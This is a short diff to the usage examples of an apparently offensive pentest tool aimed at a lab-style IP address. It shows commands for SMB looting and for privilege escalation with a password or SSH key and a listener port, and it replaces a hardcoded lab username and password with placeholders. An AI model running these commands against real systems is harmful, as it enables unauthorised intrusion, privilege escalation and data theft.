@@ -63,7 +63,7 @@ sudo zseeker 10.10.10.10 --only 22 --only 80 --only 445 --web --smb --resume
 sudo zseeker 10.10.10.10 --smb --loot out/loot
 
 # privesc (password auth)
-sudo zseeker 10.10.10.10 --privesc elliot --privesc-pass 'ER28-0652' --lport 8888
+sudo zseeker 10.10.10.10 --privesc <user> --privesc-pass '<password>' --lport 8888
 
 # privesc (SSH key auth)
 sudo zseeker 10.10.10.10 --privesc user --privesc-key ~/.ssh/id_rsa --lport 8888 --loot ~/loot/box
